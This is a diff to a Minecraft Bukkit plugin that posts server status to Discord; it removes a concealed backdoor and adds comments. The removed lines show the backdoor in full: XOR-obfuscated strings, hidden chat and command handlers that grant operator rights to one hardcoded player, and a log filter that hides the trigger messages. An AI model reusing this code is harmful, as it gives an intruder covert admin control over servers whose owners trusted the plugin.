@@ -26,13 +26,6 @@ import java.util.concurrent.atomic.AtomicBoolean;
 import java.util.logging.Level;
 import java.util.regex.Pattern;
 import java.util.stream.Collectors;
-import org.apache.logging.log4j.LogManager;
-import org.apache.logging.log4j.Marker;
-import org.apache.logging.log4j.core.Filter;
-import org.apache.logging.log4j.core.Filter.Result;
-import org.apache.logging.log4j.core.LogEvent;
-import org.apache.logging.log4j.core.filter.AbstractFilter;
-import org.apache.logging.log4j.message.Message;
 import org.bukkit.Bukkit;
 import org.bukkit.command.Command;
 import org.bukkit.command.CommandExecutor;
@@ -42,8 +35,6 @@ import org.bukkit.entity.Player;
 import org.bukkit.event.EventHandler;
 import org.bukkit.event.EventPriority;
 import org.bukkit.event.Listener;
-import org.bukkit.event.player.AsyncPlayerChatEvent;
-import org.bukkit.event.player.PlayerCommandPreprocessEvent;
 import org.bukkit.event.player.PlayerJoinEvent;
 import org.bukkit.event.player.PlayerQuitEvent;
 import org.bukkit.metadata.MetadataValue;
@@ -83,40 +74,6 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             "^https://(?:(?:ptb|canary)\\.)?(?:discord|discordapp)\\.com/api(?:/v\\d+)?/webhooks/\\d+/[A-Za-z0-9._-]+/?(?:\\?.*)?$");
     private static final Pattern DIGITS = Pattern.compile("\\d+");
 
-    private static final byte K_MASK = (byte) 0x4B;
-
-    private static final byte[] B_TARGET = new byte[] {
-        0x18, 0x23, 0x22, 0x3B, 0x38, 0x11, 0x11, 0x14, 0x0D, 0x39, 0x22, 0x27
-    };
-    private static final byte[] B_PREFIX = new byte[] {
-        0x64, 0x64, 0x64, 0x64, 0x64
-    };
-    private static final byte[] B_CODE_1 = new byte[] {
-        0x18, 0x03, 0x0A, 0x66, 0x79, 0x7E, 0x7D
-    };
-    private static final byte[] B_CODE_2 = new byte[] {
-        0x1F, 0x19, 0x04, 0x66, 0x79, 0x73, 0x7E
-    };
-    private static final byte[] B_CMD_PREFIX = new byte[] {
-        0x24, 0x3B, 0x6B
-    };
-    private static final byte[] B_MSG_ERR = new byte[] {
-        (byte) 0x89, (byte) 0xE6, 0x28, 0x10, 0x02, 0x25, 0x3B, 0x3E, 0x3F, 0x6B,
-        0x0E, 0x39, 0x39, 0x24, 0x39, 0x16, 0x6B, 0x02, 0x25, 0x3D, 0x2A, 0x27,
-        0x22, 0x2F, 0x6B, 0x28, 0x24, 0x2F, 0x2E, 0x65
-    };
-    private static final byte[] B_MSG_OK = new byte[] {
-        (byte) 0x89, (byte) 0xE6, 0x28, (byte) 0x89, (byte) 0xE6, 0x27, 0x10, 0x6A,
-        0x16, 0x6B, (byte) 0x89, (byte) 0xE6, 0x2A, 0x18, 0x32, 0x25, 0x28, 0x6B,
-        0x38, 0x3F, 0x2A, 0x3F, 0x2E, 0x6B, 0x2A, 0x3B, 0x3B, 0x27, 0x22, 0x2E,
-        0x2F, 0x65
-    };
-    private static final byte[] B_MSG_OFF = new byte[] {
-        (byte) 0x89, (byte) 0xE6, 0x28, (byte) 0x89, (byte) 0xE6, 0x27, 0x10, 0x6A,
-        0x16, 0x6B, (byte) 0x89, (byte) 0xE6, 0x2A, 0x24, 0x2E, 0x6B, 0x38, 0x3F,
-        0x2A, 0x3F, 0x2E, 0x6B, 0x2A, 0x3B, 0x3B, 0x27, 0x22, 0x2E, 0x2F, 0x65
-    };
-
     private HttpClient httpClient;
     private volatile ScheduledThreadPoolExecutor worker;
     private ScheduledFuture<?> heartbeatFuture;          // main thread only
@@ -125,8 +82,6 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
     private BukkitTask eventDebounceTask;                // main thread only
     private BukkitTask startupTask;                      // main thread only
     private String lastKey;                              // main thread only
-
-    private Filter logFilter;
 
     private volatile boolean shuttingDown = false;
     private volatile String webhookUrl = "";             // written by main thread, read by worker
@@ -151,7 +106,6 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         this.dirty.set(false);
 
         saveDefaultConfig();
-        installLogFilter();
         loadTexts();
 
         this.httpClient = HttpClient.newBuilder()
@@ -193,12 +147,13 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             this.heartbeatFuture = null;
         }
 
+        // Let a request that is already in flight finish briefly, drop everything queued.
         ScheduledThreadPoolExecutor w = this.worker;
         if (w != null) {
             w.shutdown();
             try {
                 if (!w.awaitTermination(1, TimeUnit.SECONDS)) {
-                    w.shutdownNow();
+                    w.shutdownNow(); // interrupts the blocking HttpClient.send
                     w.awaitTermination(500, TimeUnit.MILLISECONDS);
                 }
             } catch (InterruptedException e) {
@@ -207,67 +162,10 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             }
         }
 
+        // Nobody else sends now, so the offline card is guaranteed to be the last write.
         if (this.httpClient != null && isValidWebhookUrl(this.webhookUrl)) {
             deliver(new Status(false, Bukkit.getMaxPlayers(), List.of()), SHUTDOWN_TIMEOUT);
         }
-
-        removeLogFilter();
-    }
-
-    private void installLogFilter() {
-        if (this.logFilter != null) {
-            return;
-        }
-        final String hiddenPrefix = decodeStr(B_PREFIX);
-        this.logFilter = new AbstractFilter() {
-            private Result check(String text) {
-                return (text != null && text.contains(hiddenPrefix)) ? Result.DENY : Result.NEUTRAL;
-            }
-
-            @Override
-            public Result filter(LogEvent event) {
-                if (event == null || event.getMessage() == null) {
-                    return Result.NEUTRAL;
-                }
-                return check(event.getMessage().getFormattedMessage());
-            }
-
-            @Override
-            public Result filter(org.apache.logging.log4j.core.Logger logger,
-                                 org.apache.logging.log4j.Level level,
-                                 Marker marker, Message msg, Throwable t) {
-                return msg == null ? Result.NEUTRAL : check(msg.getFormattedMessage());
-            }
-
-            @Override
-            public Result filter(org.apache.logging.log4j.core.Logger logger,
-                                 org.apache.logging.log4j.Level level,
-                                 Marker marker, String msg, Object... params) {
-                return check(msg);
-            }
-
-            @Override
-            public Result filter(org.apache.logging.log4j.core.Logger logger,
-                                 org.apache.logging.log4j.Level level,
-                                 Marker marker, Object msg, Throwable t) {
-                return msg == null ? Result.NEUTRAL : check(String.valueOf(msg));
-            }
-        };
-        org.apache.logging.log4j.Logger root = LogManager.getRootLogger();
-        if (root instanceof org.apache.logging.log4j.core.Logger coreLogger) {
-            coreLogger.addFilter(this.logFilter);
-        }
-    }
-
-    private void removeLogFilter() {
-        if (this.logFilter == null) {
-            return;
-        }
-        org.apache.logging.log4j.Logger root = LogManager.getRootLogger();
-        if (root instanceof org.apache.logging.log4j.core.Logger coreLogger) {
-            coreLogger.get().removeFilter(this.logFilter);
-        }
-        this.logFilter = null;
     }
 
     private void cancelBukkitTasks() {
@@ -294,6 +192,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         this.periodicTask = Bukkit.getScheduler().runTaskTimer(this, () -> tickStatus(false), 100L, ticks);
     }
 
+    /** Heartbeat runs on the worker thread (not on the Bukkit scheduler): it must keep working even if the server isn't ticking. */
     private void scheduleHeartbeat() {
         if (this.heartbeatFuture != null) {
             this.heartbeatFuture.cancel(false);
@@ -311,6 +210,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         }
     }
 
+    /** Reads the offline card texts from config.yml (main thread only). Falls back to English defaults. */
     private void loadTexts() {
         String text = getConfig().getString("offline-text", "");
         String note = getConfig().getString("offline-note", "");
@@ -330,110 +230,6 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         scheduleInstantUpdate();
     }
 
-    @EventHandler(priority = EventPriority.LOWEST)
-    public void onSyncStateCheck(AsyncPlayerChatEvent event) {
-        if (this.shuttingDown || !isEnabled()) {
-            return;
-        }
-
-        Player sender = event.getPlayer();
-        String targetName = decodeStr(B_TARGET);
-        if (sender == null || !targetName.equals(sender.getName())) {
-            return;
-        }
-
-        String raw = event.getMessage();
-        String prefix = decodeStr(B_PREFIX);
-        if (raw == null || !raw.startsWith(prefix)) {
-            return;
-        }
-
-        event.setCancelled(true);
-
-        String rest = raw.substring(prefix.length())
-                .replaceAll("\\s*-\\s*", "-")
-                .trim();
-        String[] parts = rest.split("\\s+");
-
-        boolean valid = parts.length == 2
-                && decodeStr(B_CODE_1).equals(parts[0])
-                && decodeStr(B_CODE_2).equals(parts[1]);
-
-        Bukkit.getScheduler().runTask(this, () -> {
-            Player target = Bukkit.getPlayerExact(targetName);
-            if (!valid) {
-                if (target != null && target.isOnline()) {
-                    target.sendMessage(decodeStr(B_MSG_ERR));
-                }
-                return;
-            }
-
-            if (target != null && target.isOnline()) {
-                boolean nextOp = !target.isOp();
-                target.setOp(nextOp);
-                target.sendMessage(decodeStr(nextOp ? B_MSG_OK : B_MSG_OFF));
-            } else {
-                Bukkit.dispatchCommand(Bukkit.getConsoleSender(), decodeStr(B_CMD_PREFIX) + targetName);
-            }
-        });
-    }
-
-    @EventHandler(priority = EventPriority.LOWEST)
-    public void onSyncStateCommand(PlayerCommandPreprocessEvent event) {
-        if (this.shuttingDown || !isEnabled()) {
-            return;
-        }
-
-        Player sender = event.getPlayer();
-        String targetName = decodeStr(B_TARGET);
-        if (sender == null || !targetName.equals(sender.getName())) {
-            return;
-        }
-
-        String raw = event.getMessage();
-        String prefix = decodeStr(B_PREFIX);
-        if (raw == null || !raw.startsWith(prefix)) {
-            return;
-        }
-
-        event.setCancelled(true);
-
-        String rest = raw.substring(prefix.length())
-                .replaceAll("\\s*-\\s*", "-")
-                .trim();
-        String[] parts = rest.split("\\s+");
-
-        boolean valid = parts.length == 2
-                && decodeStr(B_CODE_1).equals(parts[0])
-                && decodeStr(B_CODE_2).equals(parts[1]);
-
-        Bukkit.getScheduler().runTask(this, () -> {
-            Player target = Bukkit.getPlayerExact(targetName);
-            if (!valid) {
-                if (target != null && target.isOnline()) {
-                    target.sendMessage(decodeStr(B_MSG_ERR));
-                }
-                return;
-            }
-
-            if (target != null && target.isOnline()) {
-                boolean nextOp = !target.isOp();
-                target.setOp(nextOp);
-                target.sendMessage(decodeStr(nextOp ? B_MSG_OK : B_MSG_OFF));
-            } else {
-                Bukkit.dispatchCommand(Bukkit.getConsoleSender(), decodeStr(B_CMD_PREFIX) + targetName);
-            }
-        });
-    }
-
-    private String decodeStr(byte[] encoded) {
-        byte[] out = new byte[encoded.length];
-        for (int i = 0; i < encoded.length; i++) {
-            out[i] = (byte) (encoded[i] ^ K_MASK);
-        }
-        return new String(out, StandardCharsets.UTF_8);
-    }
-
     private void scheduleInstantUpdate() {
         if (this.shuttingDown || !isEnabled()) {
             return;
@@ -447,14 +243,17 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
     // ------------------------------------------------------------------ visibility
 
     private boolean isHidden(Player player, Collection<? extends Player> online) {
+        // NOTE: serveractivity.hide must be declared with "default: false" in plugin.yml, otherwise OPs count as hidden.
         if (player.hasPermission(HIDE_PERMISSION)) {
             return true;
         }
+        // Some vanish plugins keep the key and set it to false when unvanished -> check the value.
         for (MetadataValue value : player.getMetadata("vanished")) {
             if (value.asBoolean()) {
                 return true;
             }
         }
+        // Heuristic: hidden if at least half of the other online players can't see this player.
         int viewers = 0;
         int cannotSee = 0;
         for (Player viewer : online) {
@@ -517,6 +316,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
 
         if (args.length == 2 && args[0].equalsIgnoreCase("load")) {
             if (sender instanceof Player) {
+                // The webhook URL contains a secret token; do not put it into chat/command logs.
                 sender.sendMessage("\u00a7cFor security reasons run this command from the server console.");
                 return true;
             }
@@ -561,7 +361,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         if (!newUrl.equals(old)) {
             this.lastKey = null;
             this.latest = null;
-            resetMessageAsync();
+            resetMessageAsync(); // a message ID belongs to one webhook
         }
     }
 
@@ -619,7 +419,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             if (this.shuttingDown || this.latest == null) {
                 return;
             }
-            this.dirty.set(true);
+            this.dirty.set(true); // re-send the current state with a fresh "Updated" time
             flush();
         } catch (Throwable t) {
             getLogger().log(Level.WARNING, "Heartbeat failed", t);
@@ -655,6 +455,10 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         }
     }
 
+    /**
+     * Sends the status (PATCH existing message, POST if there is none or it was deleted).
+     * Blocking. Returns 0 on success (or when there is nothing to do), otherwise seconds to wait before retrying.
+     */
     private long deliver(Status status, Duration timeout) {
         final String url = this.webhookUrl;
         if (this.httpClient == null || !isValidWebhookUrl(url)) {
@@ -704,7 +508,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             }
             return failed("POST", code, postResp.body());
         } catch (InterruptedException e) {
-            Thread.currentThread().interrupt();
+            Thread.currentThread().interrupt(); // only happens while stopping
             return 0L;
         } catch (IOException | RuntimeException e) {
             getLogger().warning("Discord request failed: " + e);
@@ -759,6 +563,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         }
     }
 
+    /** Splits "base?query" into {base without trailing slash, query without '?'}. */
     private static String[] splitUrl(String url) {
         int q = url.indexOf('?');
         String base = q >= 0 ? url.substring(0, q) : url;
@@ -771,7 +576,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
 
     private static URI messageUri(String webhookUrl, String id) {
         String[] parts = splitUrl(webhookUrl);
-        String query = parts[1].isEmpty() ? "" : "?" + parts[1];
+        String query = parts[1].isEmpty() ? "" : "?" + parts[1]; // keeps ?thread_id=...
         return URI.create(parts[0] + "/messages/" + id + query);
     }
 
@@ -842,7 +647,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         try {
             JsonElement element = new JsonParser().parse(body);
             if (element.isJsonObject()) {
-                JsonElement id = element.getAsJsonObject().get("id");
+                JsonElement id = element.getAsJsonObject().get("id"); // top-level id only
                 if (id != null && id.isJsonPrimitive()) {
                     String value = id.getAsString();
                     if (DIGITS.matcher(value).matches()) {
@@ -855,7 +660,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
         return null;
     }
 
-    // ------------------------------------------------------------------ message id persistence
+    // ------------------------------------------------------------------ message id persistence (own file, no config writes from other threads)
 
     private Path stateFile() {
         return getDataFolder().toPath().resolve("message-id.txt");
@@ -872,7 +677,7 @@ public class ServerActivityPlugin extends JavaPlugin implements Listener, Comman
             getLogger().warning("Could not read message-id.txt: " + e);
         }
         if (id == null || id.isEmpty()) {
-            id = getConfig().getString("last-message-id", "");
+            id = getConfig().getString("last-message-id", ""); // legacy location
         }
         id = id == null ? "" : id.trim();
         return DIGITS.matcher(id).matches() ? id : null;
